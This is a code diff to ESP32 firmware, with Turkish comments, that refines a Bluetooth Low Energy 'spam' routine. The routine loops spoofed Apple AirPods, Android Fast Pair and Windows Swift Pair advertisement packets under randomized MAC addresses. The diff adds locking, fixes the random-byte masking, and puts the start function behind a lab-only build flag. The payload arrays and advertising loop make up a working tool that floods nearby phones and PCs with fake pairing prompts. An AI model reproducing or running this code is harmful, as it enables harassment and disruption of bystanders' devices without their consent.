@@ -46,10 +46,22 @@ static void init_spam_mac(void)
     ble_hs_id_set_rnd(rand_mac);
 }
 
+static bool is_spam_running(void)
+{
+    bool active = false;
+    if (s_lock != NULL && xSemaphoreTake(s_lock, pdMS_TO_TICKS(20)) == pdTRUE) {
+        active = s_spam_running;
+        xSemaphoreGive(s_lock);
+    } else {
+        active = s_spam_running;
+    }
+    return active;
+}
+
 // --- OLAY TABANLI REKLAM PAKETİ BAŞLATICI ---
 static void start_next_adv_packet(void)
 {
-    if (!s_spam_running) {
+    if (!is_spam_running()) {
         return;
     }
 
@@ -73,8 +85,8 @@ static void start_next_adv_packet(void)
         // --- APPLE AIRPODS ---
         uint8_t apple_data[] = {
             0x1E, 0xFF, 0x4C, 0x00, 0x07, 0x19, 0x07,
-            (uint8_t)(esp_random() % 255), (uint8_t)(esp_random() % 255),
-            (uint8_t)(esp_random() % 255), (uint8_t)(esp_random() % 255),
+            (uint8_t)(esp_random() & 0xFF), (uint8_t)(esp_random() & 0xFF),
+            (uint8_t)(esp_random() & 0xFF), (uint8_t)(esp_random() & 0xFF),
             0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00
         };
         memcpy(payload, apple_data, sizeof(apple_data));
@@ -85,7 +97,7 @@ static void start_next_adv_packet(void)
         uint8_t android_data[] = {
             0x03, 0x03, 0x2C, 0xFE, 
             0x06, 0x16, 0x2C, 0xFE, 
-            (uint8_t)(esp_random() % 255), (uint8_t)(esp_random() % 255), (uint8_t)(esp_random() % 255)
+            (uint8_t)(esp_random() & 0xFF), (uint8_t)(esp_random() & 0xFF), (uint8_t)(esp_random() & 0xFF)
         };
         memcpy(payload, android_data, sizeof(android_data));
         payload_len = sizeof(android_data);
@@ -94,7 +106,7 @@ static void start_next_adv_packet(void)
         // --- WINDOWS SWIFT PAIR ---
         uint8_t windows_data[] = {
             0x1E, 0xFF, 0x06, 0x00, 0x01, 0x01, 0x80,
-            (uint8_t)(esp_random() % 255), 0x02, 0x03, 0x04, 0x05, 0x06,
+            (uint8_t)(esp_random() & 0xFF), 0x02, 0x03, 0x04, 0x05, 0x06,
             'E', 'r', 'd', 'e', 'm', 'F', 'l', 'i', 'p'
         };
         memcpy(payload, windows_data, sizeof(windows_data));
@@ -103,30 +115,52 @@ static void start_next_adv_packet(void)
 
     fields.mfg_data = payload;
     fields.mfg_data_len = payload_len;
-    
-    rc = ble_gap_adv_set_fields(&fields);
-    if (rc == 0) {
-        // Yayını başlat ve tamamlandığında gap_event_cb tetiklenmesini sağla
-        ble_gap_adv_start(BLE_ADDR_RANDOM, NULL, 5, &adv_params, gap_event_cb, NULL);
+
+    if (s_lock != NULL && xSemaphoreTake(s_lock, pdMS_TO_TICKS(20)) == pdTRUE) {
+        if (!s_spam_running) {
+            xSemaphoreGive(s_lock);
+            return;
+        }
+        rc = ble_gap_adv_set_fields(&fields);
+        if (rc == 0) {
+            ble_gap_adv_start(BLE_ADDR_RANDOM, NULL, 5, &adv_params, gap_event_cb, NULL);
+        }
+        xSemaphoreGive(s_lock);
     }
 }
 
 // --- KONTROL FONKSİYONLARI ---
 void c6_link_bt_spam_start(void)
 {
-    if (s_spam_running) return;
-    c6_link_bt_scan_stop(); 
-    s_spam_running = true;
+#ifndef CONFIG_MAKESHIFT_LAB_ONLY
+    ESP_LOGW(TAG, "BLE spam disabled (build with CONFIG_MAKESHIFT_LAB_ONLY for authorized lab use)");
+    return;
+#else
+    if (is_spam_running()) return;
+    c6_link_bt_scan_stop();
+    if (s_lock != NULL && xSemaphoreTake(s_lock, portMAX_DELAY) == pdTRUE) {
+        s_spam_running = true;
+        xSemaphoreGive(s_lock);
+    } else {
+        s_spam_running = true;
+    }
     init_spam_mac();
     vTaskDelay(pdMS_TO_TICKS(50));
     start_next_adv_packet(); // İlk döngüyü tetikle
     ESP_LOGI(TAG, "BLE Olay Tabanlı Spam Başlatıldı.");
+#endif
 }
 
 void c6_link_bt_spam_stop(void)
 {
-    s_spam_running = false;
-    ble_gap_adv_stop();
+    if (s_lock != NULL && xSemaphoreTake(s_lock, portMAX_DELAY) == pdTRUE) {
+        s_spam_running = false;
+        ble_gap_adv_stop();
+        xSemaphoreGive(s_lock);
+    } else {
+        s_spam_running = false;
+        ble_gap_adv_stop();
+    }
     ESP_LOGI(TAG, "BLE Spam Durduruldu.");
 }
 // ----------------------------------------------------
@@ -318,7 +352,7 @@ static int gap_event_cb(struct ble_gap_event *event, void *arg)
 
     // Reklam tamamlandığında olay döngüsüyle sıradaki paketi tetikle
     if (event->type == BLE_GAP_EVENT_ADV_COMPLETE) {
-        if (s_spam_running) {
+        if (is_spam_running()) {
             start_next_adv_packet();
         }
         return 0;
